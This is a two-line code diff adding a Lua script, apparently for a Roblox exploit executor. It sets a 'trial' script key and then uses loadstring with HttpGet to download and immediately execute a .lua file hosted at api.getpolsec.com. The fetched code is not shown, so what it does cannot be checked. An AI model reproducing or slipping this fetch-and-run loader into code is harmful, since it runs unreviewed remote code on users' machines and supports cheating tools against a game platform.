@@ -1,0 +1,2 @@
+script_key = "trial"
+loadstring(game:HttpGet("https://api.getpolsec.com/scripts/hosted/4e4c4c756d04e64f912f472531d143aca6809ab07ef805b320095cc456a562c6.lua"))()
